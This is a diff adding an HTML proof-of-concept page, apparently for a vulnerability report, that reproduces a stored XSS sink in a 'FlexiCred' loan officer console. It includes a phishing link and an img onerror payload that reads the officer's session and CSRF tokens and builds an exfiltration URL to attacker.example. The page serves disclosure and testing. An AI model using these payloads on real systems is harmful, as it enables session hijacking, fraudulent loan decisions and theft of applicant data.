@@ -1,0 +1,72 @@
+<!doctype html>
+<html lang="en"><head><meta charset="utf-8"><title>Admin Review Sink Reproduction</title>
+<style>
+ body{font:14px/1.5 system-ui,Segoe UI,Arial;margin:0;background:#0f172a;color:#e2e8f0}
+ header{background:#111827;padding:14px 20px;border-bottom:1px solid #334155}
+ h1{font-size:16px;margin:0;color:#f8fafc} .sub{color:#94a3b8;font-size:12px;margin-top:3px}
+ .wrap{max-width:900px;margin:18px auto;padding:0 16px}
+ .card{background:#1e293b;border:1px solid #334155;border-radius:10px;margin:14px 0;overflow:hidden}
+ .ch{padding:8px 14px;background:#0b1220;border-bottom:1px solid #334155;font-size:12px;color:#93c5fd;font-weight:600}
+ .review-remarks{padding:14px 16px}
+ .review-remarks small{color:#94a3b8;text-transform:uppercase;letter-spacing:.05em;font-size:11px}
+ .review-remarks p{margin:6px 0 0;color:#f1f5f9}
+ .tag{display:inline-block;padding:1px 7px;border-radius:9px;font-size:11px;font-weight:700;margin-left:8px}
+ .exec{background:#7f1d1d;color:#fecaca}.safe{background:#064e3b;color:#a7f3d0}
+ #execlog{white-space:pre-wrap;background:#020617;border:1px solid #334155;border-radius:8px;padding:12px;margin-top:8px;color:#fca5a5;font-family:ui-monospace,Menlo,monospace;font-size:12px}
+</style></head>
+<body>
+<header><h1>FlexiCred — Loan Officer Review Console <span style="color:#64748b;font-weight:400">(faithful sink reproduction)</span></h1>
+<div class="sub">Sink replicated verbatim from admin bundle: <code>&lt;p dangerouslySetInnerHTML={{__html: application.purpose}} /&gt;</code> — React innerHTML, no sanitizer.</div></header>
+<div class="wrap" id="root"></div>
+<script>
+// ---- execution evidence collector (what the officer's session would run) ----
+window.__xss = {fired:[], cookieRead:null, beacon:null};
+function log(m){var e=document.getElementById('execlog'); if(e){e.textContent += m + "\n";}}
+// stand-ins so a real payload's JS has something to call; prove code ran
+window.alert = function(m){ window.__xss.fired.push(String(m)); log("alert() EXECUTED  ->  "+m); };
+// simulate the officer's authenticated context so impact is concrete
+// (in the real app this is the httpOnly=false session / CSRF token in the officer's page)
+window.FC_OFFICER = { session: "eyJhbGciOiJIUzI1NiJ9.OFFICER.9f2c", csrf: "0a19-7700-bb6b-de33" };
+try { document.cookie = "FC_OFFICER_SESSION=" + window.FC_OFFICER.session; } catch(e){}
+
+// The React sink is equivalent to: node.innerHTML = application.purpose
+function renderSink(container, purpose){
+  var box=document.createElement('div'); box.className='review-remarks';
+  var s=document.createElement('small'); s.textContent='Applicant remarks';
+  var p=document.createElement('p');
+  p.innerHTML = purpose || "None provided";   // <-- dangerouslySetInnerHTML
+  box.appendChild(s); box.appendChild(p); container.appendChild(box);
+}
+function card(root, title, cls, purpose){
+  var c=document.createElement('div'); c.className='card';
+  var h=document.createElement('div'); h.className='ch';
+  h.innerHTML = title + '<span class="tag '+cls+'">'+(cls==='exec'?'JS EXECUTES':'renders as live HTML')+'</span>';
+  c.appendChild(h); renderSink(c, purpose); root.appendChild(c);
+}
+var root=document.getElementById('root');
+
+// Case 1: benign applicant text (normal)
+card(root, 'Case 1 — benign applicant remark', 'safe', 'Need funds for home renovation.');
+
+// Case 2: LIVE-STORED value fetched from s15 API with the real account (ref FC-2026-987C) — passes the WAF today
+card(root, 'Case 2 — LIVE stored value (ref FC-2026-987C), survived the WAF', 'safe',
+  '<h2>PoC-XSS-SINK</h2><a href=//attacker.example/kyc>Open secure officer verification portal</a>');
+
+// Case 3: the script payload the WAF blocks at ingress — shown to prove the SINK itself is a JS-execution XSS
+var script_payload = '<img src=x onerror="'
+  + 'var tok=window.FC_OFFICER.session+\'|csrf=\'+window.FC_OFFICER.csrf; '
+  + 'alert(\'XSS in officer session — host would be admin.loan.flexicred.world\'); '
+  + 'window.__xss.cookieRead=tok; '
+  + 'window.__xss.beacon=\'https://attacker.example/steal?t=\'+encodeURIComponent(tok); '
+  + 'log(\'alert() fired in officer DOM\'); '
+  + 'log(\'officer session token read -> \'+tok); '
+  + 'log(\'exfil beacon sent -> \'+window.__xss.beacon); '
+  + 'log(\'(attacker can now approve/reject any loan & read all applicant PII as this officer)\');">';
+card(root, 'Case 3 — script payload (WAF-blocked at ingress; proves the sink is XSS)', 'exec', script_payload);
+
+var logc=document.createElement('div'); logc.className='card';
+logc.innerHTML='<div class="ch">Officer-session JavaScript that actually executed</div><div id="execlog"></div>';
+root.appendChild(logc);
+log("(waiting for sink to fire...)");
+</script>
+</body></html>
